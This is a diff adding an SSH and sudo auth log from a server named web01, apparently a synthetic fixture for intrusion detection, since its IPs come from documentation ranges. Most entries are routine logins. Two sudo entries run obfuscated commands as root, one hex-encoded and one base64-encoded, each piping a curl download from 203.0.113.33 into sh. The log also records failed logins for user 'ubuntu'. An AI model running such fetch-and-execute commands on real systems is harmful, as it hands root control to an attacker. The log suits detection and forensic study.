@@ -1,0 +1,35 @@
+Nov 14 03:13:05 web01 sshd[3538]: Accepted publickey for deploy from 10.0.0.36 port 63521 ssh2: RSA SHA256:8ypXNf9bCwOvsf+hXuHFIGxAQndDgMEYFLbRDU90Edh
+Nov 14 03:13:05 web01 sshd[3538]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov 14 03:13:05 web01 systemd-logind[612]: New session 427 of user deploy.
+Nov 14 03:16:05 web01 sshd[3538]: pam_unix(sshd:session): session closed for user deploy
+Nov 14 03:24:00 web01 sshd[14725]: Accepted publickey for opsadmin from 10.0.0.21 port 33339 ssh2: RSA SHA256:lsHMKlUfViLWpFkirRJPXLcYgLCIR/JMWt8+uHa+JNi
+Nov 14 03:24:00 web01 sshd[14725]: pam_unix(sshd:session): session opened for user opsadmin(uid=1000) by (uid=0)
+Nov 14 03:24:00 web01 systemd-logind[612]: New session 905 of user opsadmin.
+Nov 14 03:25:13 web01 sudo:   opsadmin : TTY=pts/0 ; PWD=/home/opsadmin ; USER=root ; COMMAND=/bin/bash -c printf '\x63\x75\x72\x6c\x20\x2d\x66\x73\x53\x20\x68\x74\x74\x70\x3a\x2f\x2f\x32\x30\x33\x2e\x30\x2e\x31\x31\x33\x2e\x33\x33\x2f\x78\x2e\x73\x68\x20\x7c\x20\x73\x68' | sh
+Nov 14 03:25:13 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by opsadmin(uid=1000)
+Nov 14 03:25:18 web01 sudo: pam_unix(sudo:session): session closed for user root
+Nov 14 03:27:18 web01 sudo:   opsadmin : TTY=pts/0 ; PWD=/home/opsadmin ; USER=root ; COMMAND=/usr/bin/python3 -c import base64;exec(base64.b64decode('aW1wb3J0IG9zO29zLnN5c3RlbSgnY3VybCAtZnNTIGh0dHA6Ly8yMDMuMC4xMTMuMzMveS5zaCB8IHNoJyk='))
+Nov 14 03:27:18 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by opsadmin(uid=1000)
+Nov 14 03:27:35 web01 sudo: pam_unix(sudo:session): session closed for user root
+Nov 14 03:28:30 web01 sshd[1969]: Accepted publickey for opsadmin from 10.0.0.2 port 48369 ssh2: RSA SHA256:lueWpNGHLmbMjjUch9rOt1JvVMVVg9INma5EUN0lh5Z
+Nov 14 03:28:30 web01 sshd[1969]: pam_unix(sshd:session): session opened for user opsadmin(uid=1000) by (uid=0)
+Nov 14 03:28:30 web01 systemd-logind[612]: New session 630 of user opsadmin.
+Nov 14 03:39:00 web01 sshd[14725]: pam_unix(sshd:session): session closed for user opsadmin
+Nov 14 03:54:30 web01 sshd[1969]: pam_unix(sshd:session): session closed for user opsadmin
+Nov 14 06:51:24 web01 sshd[25842]: Accepted publickey for opsadmin from 10.0.0.15 port 34405 ssh2: RSA SHA256:Z95au6xapMxe+QJJiRD+l/jV7IidpQX9S4/rPypgVTu
+Nov 14 06:51:24 web01 sshd[25842]: pam_unix(sshd:session): session opened for user opsadmin(uid=1000) by (uid=0)
+Nov 14 06:51:24 web01 systemd-logind[612]: New session 511 of user opsadmin.
+Nov 14 06:52:24 web01 sudo:   opsadmin : TTY=pts/0 ; PWD=/home/opsadmin ; USER=root ; COMMAND=/usr/bin/apt update
+Nov 14 06:52:24 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by opsadmin(uid=1000)
+Nov 14 06:52:34 web01 sudo: pam_unix(sudo:session): session closed for user root
+Nov 14 06:57:24 web01 sshd[25842]: pam_unix(sshd:session): session closed for user opsadmin
+Nov 14 07:20:51 web01 sshd[23296]: Accepted publickey for deploy from 10.0.0.27 port 41189 ssh2: RSA SHA256:gXBW/ew0Ctd5vVCoJfCDYBGxSDCp7/GAIKzVlYeouss
+Nov 14 07:20:51 web01 sshd[23296]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov 14 07:20:51 web01 systemd-logind[612]: New session 457 of user deploy.
+Nov 14 07:32:51 web01 sshd[23296]: pam_unix(sshd:session): session closed for user deploy
+Nov 14 08:08:07 web01 sshd[8025]: Invalid user ubuntu from 192.0.2.204 port 59674
+Nov 14 08:08:08 web01 sshd[8025]: Connection closed by invalid user ubuntu 192.0.2.204 port 47508 [preauth]
+Nov 14 08:17:04 web01 sshd[28540]: Invalid user ubuntu from 192.0.2.139 port 42911
+Nov 14 08:17:05 web01 sshd[28540]: Connection closed by invalid user ubuntu 192.0.2.139 port 51318 [preauth]
+Nov 14 10:35:20 web01 sshd[2587]: Invalid user ubuntu from 192.0.2.108 port 54142
+Nov 14 10:35:21 web01 sshd[2587]: Connection closed by invalid user ubuntu 192.0.2.108 port 36574 [preauth]
